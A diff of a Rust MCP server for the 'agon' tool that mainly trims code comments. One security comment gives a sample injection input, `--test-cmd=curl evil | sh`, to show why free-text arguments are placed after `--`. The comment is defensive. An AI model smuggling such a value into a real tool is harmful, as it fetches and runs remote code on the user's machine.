@@ -1,11 +1,8 @@
-//! MCP server: expose the agon commands as tools any MCP client (Claude
-//! Desktop, other assistants) can call over stdio.
+//! MCP server: expose agon commands as tools any MCP client can call over stdio.
 //!
-//! It speaks JSON-RPC 2.0 over stdin/stdout — one message per line, which is
-//! the MCP stdio transport. Each tool shells out to THIS binary's own
-//! subcommand with `--json` (located via `current_exe`), so the MCP surface
-//! reuses every bit of the CLI's config resolution, judging, and apply logic
-//! instead of duplicating it — and it stays in sync as the commands evolve.
+//! JSON-RPC 2.0, one message per line. Each tool shells out to this binary
+//! with `--json` (via `current_exe`), so we reuse the CLI's config, judging,
+//! and apply logic instead of duplicating it.
 
 use std::collections::HashMap;
 use std::process::Stdio;
@@ -23,27 +20,23 @@ type SharedOut = Arc<Mutex<Stdout>>;
 /// MCP protocol version we answer with by default (our latest).
 const PROTOCOL_VERSION: &str = "2025-06-18";
 
-/// The protocol versions this server actually implements. `initialize` only
-/// echoes a client's requested version if it's one of these — never claiming
-/// support for a version we don't speak.
+/// Protocol versions we implement. `initialize` only echoes a client's
+/// requested version if it's one of these; never claim a version we don't speak.
 const SUPPORTED_VERSIONS: &[&str] = &["2025-06-18", "2025-03-26", "2024-11-05"];
 
 /// Run the stdio MCP server until the client closes stdin.
 pub async fn serve() -> Result<()> {
-    // stderr is safe for logs; stdout is the protocol channel and must carry
-    // nothing but newline-delimited JSON-RPC.
+    // stderr is for logs; stdout is the protocol channel (newline JSON-RPC only).
     eprintln!("agon mcp: ready on stdio ({} tools)", tool_list().len());
 
     let mut lines = BufReader::new(tokio::io::stdin()).lines();
-    // Each message is handled on its own task so a long tools/call (a
-    // multi-minute race) doesn't stall the read loop — pings, further requests,
-    // and cancellations are still handled while it runs. A shared, locked writer
-    // keeps the interleaved responses from tearing each other on stdout;
-    // JSON-RPC matches replies to requests by id, so out-of-order is fine.
+    // Each message on its own task so a long tools/call doesn't stall the
+    // read loop (pings and cancellations still land). Locked writer so
+    // interleaved responses don't tear; JSON-RPC matches by id, so
+    // out-of-order is fine.
     let stdout: SharedOut = Arc::new(Mutex::new(tokio::io::stdout()));
-    // In-flight tools/call tasks keyed by request id, so notifications/cancelled
-    // can abort one. Aborting drops its Child, which is kill_on_drop, so the
-    // `agon` subprocess dies at once — stopping the race and freeing its slot.
+    // In-flight tools/call tasks keyed by request id so cancelled can abort
+    // one. Aborting drops the Child (`kill_on_drop`), so the subprocess dies.
     let inflight: Arc<Mutex<HashMap<String, AbortHandle>>> = Arc::new(Mutex::new(HashMap::new()));
     let mut tasks = JoinSet::new();
     while let Some(line) = lines.next_line().await.context("reading stdin")? {
@@ -64,8 +57,7 @@ pub async fn serve() -> Result<()> {
         };
         let method = req.get("method").and_then(Value::as_str).unwrap_or("");
 
-        // Cancellation is handled inline (it must not queue behind a running
-        // call): abort the tracked task for that request id.
+        // Handle cancel inline so it doesn't queue behind a running call.
         if method == "notifications/cancelled" {
             if let Some(rid) = req.get("params").and_then(|p| p.get("requestId")) {
                 if let Some(handle) = inflight.lock().await.remove(&rid.to_string()) {
@@ -97,7 +89,7 @@ pub async fn serve() -> Result<()> {
             });
         }
     }
-    // Let any in-flight tool calls finish before we exit.
+    // Drain in-flight tool calls before exit.
     while tasks.join_next().await.is_some() {}
     Ok(())
 }
@@ -134,8 +126,8 @@ async fn handle_tool_call(req: Value, stdout: &SharedOut) {
         .and_then(|m| m.get("progressToken"))
         .cloned();
 
-    // A tool failure is reported IN the result (isError: true), not as a
-    // JSON-RPC protocol error — the MCP convention, so the model sees it.
+    // Tool failure goes in the result (`isError: true`), not as a JSON-RPC
+    // protocol error. MCP convention, so the model sees it.
     let response = match run_tool(&name, &args, progress_token.as_ref(), stdout).await {
         Ok(text) => success(id, json!({ "content": [text_block(&text)] })),
         Err(e) => success(
@@ -148,8 +140,8 @@ async fn handle_tool_call(req: Value, stdout: &SharedOut) {
 
 /// Route one JSON-RPC message to a response, or `None` for a notification.
 ///
-/// Requests carry an `id` and expect a reply; notifications have no `id` and
-/// must never be answered — that's why every arm keys off `id`.
+/// Requests carry an `id` and expect a reply; notifications have no `id`
+/// and must never be answered. Every arm keys off `id` for that reason.
 async fn dispatch(req: Value) -> Option<Value> {
     let method = req
         .get("method")
@@ -161,9 +153,8 @@ async fn dispatch(req: Value) -> Option<Value> {
     match method.as_str() {
         "initialize" => {
             let id = id?;
-            // Agree on a version we actually implement: echo the client's if we
-            // support it, otherwise answer with our latest. Never claim support
-            // for a version we don't speak (the MCP spec's negotiation rule).
+            // Echo the client's version if we support it, else our latest.
+            // Never claim a version we don't speak.
             let requested = req
                 .get("params")
                 .and_then(|p| p.get("protocolVersion"))
@@ -183,10 +174,8 @@ async fn dispatch(req: Value) -> Option<Value> {
         }
         "ping" => id.map(|id| success(id, json!({}))),
         "tools/list" => id.map(|id| success(id, json!({ "tools": tool_list() }))),
-        // tools/call is handled by handle_tool_call (it streams progress), and
-        // notifications/cancelled inline in serve — neither reaches here.
-        // Notifications and unknown methods: reply with an error only if it was
-        // a request (had an id); stay silent on notifications.
+        // tools/call and notifications/cancelled are handled in serve.
+        // Unknown methods: error only if it was a request (had an id).
         _ => id.map(|id| error(id, -32601, &format!("method not found: {method}"))),
     }
 }
@@ -219,11 +208,10 @@ fn tool_list() -> Vec<Value> {
             "description": "Shell command the judge runs in each worktree (default: from .agon.toml or auto-detected)"
         })
     };
-    // MCP tool annotations, so a client can reason about a tool before calling.
-    // readOnlyHint = no side effects. openWorldHint = touches things outside a
-    // closed system (spawns agents, network, runs the repo's tests).
-    // destructiveHint stays false everywhere: agon writes patches and derived
-    // ratings, it never destroys the user's code.
+    // Annotations for the client. readOnlyHint = no side effects.
+    // openWorldHint = spawns agents / hits the network / runs tests.
+    // destructiveHint stays false: we write patches and ratings, never
+    // destroy the user's code.
     let anno = |read_only: bool, open_world: bool| {
         json!({
             "readOnlyHint": read_only,
@@ -309,7 +297,7 @@ fn tool_list() -> Vec<Value> {
         }),
         json!({
             "name": "agon_leaderboard",
-            "description": "Show the per-repo skill ratings — which model actually wins on this codebase.",
+            "description": "Show the per-repo skill ratings - which model actually wins on this codebase.",
             "annotations": anno(true, false),
             "inputSchema": {
                 "type": "object",
@@ -348,12 +336,11 @@ fn tool_argv(name: &str, args: &Value) -> Result<Vec<String>> {
         push_flag(v, "--agents", args, "agents");
         push_flag(v, "--test-cmd", args, "test_cmd");
     };
-    // The free-text positional (task/hint/brief) is captured here and appended
-    // LAST, behind a literal `--`. That is a SECURITY boundary: without it a
-    // client could smuggle CLI flags through natural-language text — e.g. a
-    // "hint" of `--test-cmd=curl evil | sh` would be reparsed by clap as the
-    // real flag, and the judge runs --test-cmd via `sh -c` = arbitrary command
-    // execution. After `--`, clap treats the value as a plain positional.
+    // Free-text positional (task/hint/brief) goes LAST, behind `--`.
+    // Security: without that, a client could smuggle CLI flags through
+    // natural-language text (e.g. hint `--test-cmd=curl evil | sh`).
+    // The judge runs --test-cmd via `sh -c`. After `--`, clap treats
+    // the value as a plain positional.
     let mut positional: Option<String> = None;
     match name {
         "agon_race" => {
@@ -408,7 +395,6 @@ fn tool_argv(name: &str, args: &Value) -> Result<Vec<String>> {
     Ok(v)
 }
 
-/// Run this same binary as a subprocess with the given args and return stdout.
 fn require_str(args: &Value, key: &str) -> Result<String> {
     opt_str(args, key).with_context(|| format!("missing required argument: {key}"))
 }
@@ -427,12 +413,11 @@ fn push_flag(v: &mut Vec<String>, flag: &str, args: &Value, key: &str) {
     }
 }
 
-/// Run this same binary as a subprocess and return its stdout (the tool's JSON).
+/// Run this binary as a subprocess and return its stdout (the tool's JSON).
 ///
-/// The child's stdout is drained on its own task so a full pipe can't deadlock,
-/// while its stderr (where agon prints live progress) is read line-by-line and
-/// forwarded as MCP `notifications/progress` when the caller passed a token.
-/// `kill_on_drop` means an aborted call (cancellation) kills the subprocess.
+/// Drain stdout on its own task so a full pipe can't deadlock. Stderr is
+/// forwarded as MCP progress when the caller passed a token. `kill_on_drop`
+/// means an aborted call kills the subprocess.
 async fn run_self(
     args: &[String],
     progress_token: Option<&Value>,
@@ -448,8 +433,8 @@ async fn run_self(
         .spawn()
         .with_context(|| format!("failed to run agon {}", args.join(" ")))?;
 
-    // Drain stdout concurrently into a buffer (never block the child on a full
-    // pipe while we're reading stderr).
+    // Drain stdout concurrently so we never block the child on a full pipe
+    // while reading stderr.
     let mut child_out = child.stdout.take().expect("piped stdout");
     let out_task = tokio::spawn(async move {
         let mut buf = Vec::new();
@@ -457,8 +442,8 @@ async fn run_self(
         buf
     });
 
-    // Forward stderr lines as progress. Always drain it (even with no token) so
-    // the child can't block writing to a full stderr pipe.
+    // Always drain stderr (even with no token) so the child can't block
+    // on a full pipe.
     if let Some(child_err) = child.stderr.take() {
         let mut lines = BufReader::new(child_err).lines();
         let mut step: u64 = 0;
